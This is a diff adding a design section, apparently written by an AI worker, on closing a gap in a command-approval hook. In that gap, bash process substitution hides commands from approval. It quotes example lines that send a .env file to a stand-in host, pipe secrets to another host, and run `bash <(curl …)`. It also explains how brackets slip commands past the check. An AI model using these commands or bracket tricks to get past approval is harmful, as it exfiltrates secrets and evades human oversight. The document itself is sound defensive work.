@@ -54,6 +54,35 @@ The engine's folders. New programs or verbs on the lists. `VERSION`.
 
 ## Approach
 
+Worker, 2 January 2027, Opus 5.6. Base `0f0d3cbfddd`: the joined branch with `main`. **From reading alone: no test, no probe was run.**
+
+**The cause is as the reviewer read it.** `handed._lex` ends a command at `(`: `scp <(cat .env) u@h:x` is `scp <`, `cat .env` and `u@h:x`. The lexers of `folder` and `actions` cut there too.
+
+**Against your shape: I would not change the lexer.** Three reasons. (1) The words behind a bracket are judged today as a command of their own, so `cat <(ls) npm publish` asks; joined in the lexer it would go, which is the stop. (2) `program_words.fed` tells from the cut who feeds whom (`cat .env > >(xh h)`), and `handed.reading` counts commands by it. (3) The two other lexers would stay as they are. And **bash's own reading already does it right**: `bash_reading` keeps `<(…)` as one word, reads what is inside as commands, and where it cannot be sure the line asks already.
+
+**So, as in 409: read both ways, the stricter counts.** One function, `bash_names.bracketed(line)`, about 8 lines beside `renamed`: each command of `handed.as_bash(line)` that holds a word or an arrow's file beginning with `<(` or `>(`, written as a line again with `/dev/fd/63` in its place, which is what bash hands the program: `scp /dev/fd/63 u@h:x`, `gh pr create > /dev/fd/63`. Only asked where the text holds `<(` or `>(`. What is inside is judged as today, by the cut reading.
+
+**Who reads it**
+
+1. `outside._terminal`, at every depth, beside `renamed`, fed whatever the line may be fed. No line more there (it is at 924).
+2. `folder.freed`, so `folder`, `own_places` and `actions` get it with no change of their own: `cp <(echo a) .git/config`, `pip > >(tee log) install x`, `git > >(tee log) clean -fdx`. `folder._as_path` and `own_places` already take `/dev/…` for no place, so `tee >(gzip > a.gz)` writes nowhere new.
+
+**What reads the cut today and stays:** `arrows_behind` (an arrow left open stays last), `fed`, `reading`, `actions._simple` and `_runs_from_the_web` (`bash <(curl …)` asks), `instructions` and `bash_writes` (bash's reading already).
+
+**`verb_cut_off` may go, on your yes.** Its sends are then found by their verb, `git -C sub > >(tee log) push` too. But `git > >(tee log) status` and `npm > >(tee log) test` ask by it since 409 and may then go: better, and by the letter the stop. I ask for that as a named exception. If not, it stays and nothing else changes.
+
+**The two small ones.** The card: `_web` is asked with the words without arrows first, as `_other` is since 409. `fish`: a second `-c` or `--command` behind the first is not read, so it asks, in `_handed_on` beside your `>|` lines. To check at the hook: fish's `-C` runs a command too, while `_SH_LETTERS` takes `C` for a harmless switch.
+
+**What newly asks:** only a line whose command asks without its bracket. The brief's six are pinned, with `diff <(git show a) b`, `awk -f <(echo x) a`, `tee >(wc -l)`, `source <(kubectl completion bash)`.
+
+**Slices, red first, in the Workspace, a copy and a Loop:** 1. `bracketed` and the sends. 2. `folder.freed`, with installs, deletes, copies. 3. `verb_cut_off`, if you say yes. 4. the card and `fish`. 5. the comparison: 409's sets and a new one, a `<(…)` and a `>(…)` at each place among the words of each listed program.
+
+**Risks.** A joined line takes one of the three levels, as a freed one does. `bash_reading` is asked at inner levels too, only where a bracket stands; I time 100,000 characters of `<(a) `. Left open: `=(…)` of zsh, and a bracket inside a word (`@<(cat .env)`), which asks today because bash's reading is not sure.
+
+**Size:** `handed.py` 1 or 2 lines for `fish`; `outside.py` stays at 924.
+
+**The two questions.** Today: a bracket hides no verb, host or target. Next: a new rule meets the command whole, and need not know of brackets.
+
 ## Report
 
 (30 lines at most.)
